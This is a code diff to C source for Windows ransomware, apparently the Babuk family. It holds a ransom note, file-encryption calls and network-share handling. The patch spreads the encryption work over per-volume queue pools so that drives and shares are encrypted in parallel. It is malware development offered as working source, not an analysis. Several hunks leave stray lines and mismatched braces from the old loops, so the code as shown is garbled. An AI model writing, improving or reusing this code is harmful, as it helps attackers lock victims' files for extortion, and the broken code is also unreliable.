@@ -101,7 +101,8 @@ static const CHAR ransom_note[] =
 "---------------------------------------------------------\r\n"
 ;
 
-static QUEUE que_f;
+static QUEUE que_f[16];
+static DWORD g_npools = 1;
 static QUEUE que_h;
 static QUEUE que_p;
 static BOOL debug_mode = 0;
@@ -438,6 +439,19 @@ static BOOL _ext_skip(const WCHAR* name) {
     }
     return FALSE;
 }
+static DWORD _vol_bucket(LPCWSTR p) {
+    DWORD n = 3;
+    if (p[0] == 92 && p[1] == 92) {
+        DWORD s = 0;
+        for (DWORD i = 2; p[i]; ++i) if (p[i] == 92 && ++s == 2) { n = i; break; }
+        if (!s) n = lstrlenW(p);
+    }
+    DWORD h = 2166136261u;
+    for (DWORD i = 0; i < n && p[i]; ++i) h = (h ^ (DWORD)p[i]) * 16777619u;
+    return h % g_npools;
+}
+
+
 void _drop_note(LPCWSTR dir) {
     DWORD dwO;
     WCHAR* p = (WCHAR*)_halloc((lstrlenW(dir) + 40) * sizeof(WCHAR));
@@ -483,14 +497,19 @@ void find_files_recursive(LPCWSTR dirPath)
                 {
                     if (_ext_skip(fd.cFileName)) goto skip;
 
-                    QUEUE* q = is_high_value(fd.cFileName) ? &que_h : &que_f;
+                    QUEUE* q = is_high_value(fd.cFileName) ? &que_h : &que_f[_vol_bucket(localDir)];
                     while (_que_push(q, localDir, TRUE) == 0) {
                         INT iError = 0;
                         while (WCHAR* path = _que_pop(&que_h, FALSE, &iError)) {
                             _encrypt_file(path);
                             _hfree(path);
                         }
-                        while (WCHAR* path = _que_pop(&que_f, FALSE, &iError)) {
+                        for (DWORD b2 = 0; b2 < g_npools; b2++) {
+                        while (WCHAR* path = _que_pop(&que_f[b2], FALSE, &iError)) {
+                            _encrypt_file(path);
+                            _hfree(path);
+                        }
+                        }
                             _encrypt_file(path);
                             _hfree(path);
                         }
@@ -519,7 +538,12 @@ void find_paths_recursive(LPWSTR dirPath)
     INT iError;
     WCHAR* f_path;
     while (_que_push(&que_p, dirPath, TRUE) == 0) {
-        while ((f_path = _que_pop(&que_f, FALSE, &iError)) != 0) {
+        for (DWORD b2 = 0; b2 < g_npools; b2++) {
+        while ((f_path = _que_pop(&que_f[b2], FALSE, &iError)) != 0) {
+            _encrypt_file(f_path);
+            _hfree(f_path);
+        }
+        }
             _encrypt_file(f_path);
             _hfree(f_path);
         }
@@ -576,7 +600,7 @@ void find_paths_recursive(LPWSTR dirPath)
 DWORD WINAPI lilBabuk(LPVOID lpData) {
     INT iError = 0;
     WCHAR* path = 0;
-    if (lpData) {
+    if ((UINT_PTR)lpData == 1) {
         while (TRUE) {
             if ((path = _que_pop(&que_p, FALSE, &iError)) != 0) {
                 find_files_recursive(path);
@@ -584,7 +608,12 @@ DWORD WINAPI lilBabuk(LPVOID lpData) {
             }
             else if (iError != QUEUE_ERR_TIMEOUT) break;
 
-            while ((path = _que_pop(&que_f, FALSE, &iError)) != 0) {
+            for (DWORD b2 = 0; b2 < g_npools; b2++) {
+            while ((path = _que_pop(&que_f[b2], FALSE, &iError)) != 0) {
+                _encrypt_file(path);
+                _hfree(path);
+            }
+            }
                 _encrypt_file(path);
                 _hfree(path);
             }
@@ -595,7 +624,7 @@ DWORD WINAPI lilBabuk(LPVOID lpData) {
             _encrypt_file(path);
             _hfree(path);
         }
-        while ((path = _que_pop(&que_f, TRUE, &iError)) != 0) {
+        while ((path = _que_pop(&que_f[((UINT_PTR)lpData - 2) % g_npools], TRUE, &iError)) != 0) {
             _encrypt_file(path);
             _hfree(path);
         }
@@ -830,7 +859,9 @@ void entry() {
         if (dwNumberOfThreads > 64) dwNumberOfThreads = 64;
         DWORD dwNumberOfThreadsDivideBy2 = dwNumberOfThreads / 2;
 
-        _que_initialize(&que_f, dwNumberOfThreads * 6);
+            g_npools = dwNumberOfThreadsDivideBy2 < 16 ? dwNumberOfThreadsDivideBy2 : 16;
+            if (g_npools < 1) g_npools = 1;
+            for (DWORD b2 = 0; b2 < g_npools; b2++) _que_initialize(&que_f[b2], dwNumberOfThreads * 6);
         _que_initialize(&que_h, dwNumberOfThreads * 6);
         _que_initialize(&que_p, dwNumberOfThreadsDivideBy2 * 3);
 
@@ -843,7 +874,7 @@ void entry() {
 
             for (int i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
                 hP_Threads[i] = CreateThread(0, 0, lilBabuk, (LPVOID)1, 0, 0);
-                hF_Threads[i] = CreateThread(0, 0, lilBabuk, (LPVOID)0, 0, 0);
+                hF_Threads[i] = CreateThread(0, 0, lilBabuk, (LPVOID)(UINT_PTR)(i + 2), 0, 0);
             }
 
             WCHAR* shares = argz_value(argc, argv, L"shares");
@@ -928,7 +959,7 @@ void entry() {
                 _que_push(&que_h, 0, TRUE);
             }
             for (int i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
-                _que_push(&que_f, 0, TRUE);
+                _que_push(&que_f[i % g_npools], 0, TRUE);
             }
             WaitForMultipleObjects(dwNumberOfThreadsDivideBy2, hF_Threads, TRUE, INFINITE);
             if (g_qfreq) {
